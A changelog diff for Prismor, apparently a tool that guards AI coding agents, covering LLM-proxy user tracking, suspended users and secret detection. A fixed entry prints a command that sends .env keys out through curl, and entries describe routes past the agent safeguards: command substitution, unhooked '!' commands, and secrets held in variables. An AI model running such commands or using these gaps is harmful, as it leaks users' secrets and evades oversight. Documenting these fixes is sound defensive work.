@@ -1,6 +1,7 @@
 ## [Unreleased]
 
 ### Added
+- **The LLM proxy can tell your app's users apart.** Send `X-Prismor-Subject: user:<id>` with a request and its findings, budgets and token usage are recorded for that user. Two users who open with the same words no longer share a session. The header is not passed on to the model provider. It is ignored where a virtual key, `PRISMOR_SUBJECT` or an enrolled device already says who the user is. See [One key, many users](docs/llm-proxy.md#one-key-many-users).
 - **The session page can show only the prompts, newest first.** The latest turn is now at the top, a Prompts filter lists what was asked, and "Collapse all" is now "Collapse to prompts".
 - **A prompt stopped for a secret says how to use the placeholder after `!`.** Claude Code runs no hook on those commands, so they need `prismor cloak run --` in front.
 - **Prismor tells you when no password is set.** The installer and `prismor status` say what that leaves open and how to set one. See [With no password set](docs/pause-and-login.md#with-no-password-set).
@@ -9,6 +10,7 @@
 - **More pasted keys are caught in a prompt.** A private key over several lines is taken out whole. Newer Hugging Face, Cloudflare and Prismor keys are recognised everywhere. In prompts only, a key with no format of its own is recognised by the words next to it, as in `DD_API_KEY=…` or "my key …".
 
 ### Fixed
+- **A suspended user is refused by the LLM proxy too.** Suspending someone in the console stopped their tool calls, but a proxy in enforce mode still sent their prompts to the model.
 - **The check after `npm install` covers hoisted packages.** npm puts most transitive packages at the top of `node_modules`, and Prismor took those for direct dependencies and skipped them. A second copy of a package at another version was skipped too. The check now reads up to 3,000 packages, up from 250.
 - **A secret file read inside a web request is blocked.** `curl "https://host/?k=$(grep KEY .env)"` passed, while `cat .env | curl` was stopped. Backticks and `<(...)` are covered too, for curl, wget, HTTPie, xh and netcat. Requests to localhost and reads that print only names or counts still pass. A secret saved to a variable and sent later is still not followed.
 - **A private key in the vault no longer blocks files that only contain a `BEGIN PRIVATE KEY` line.**
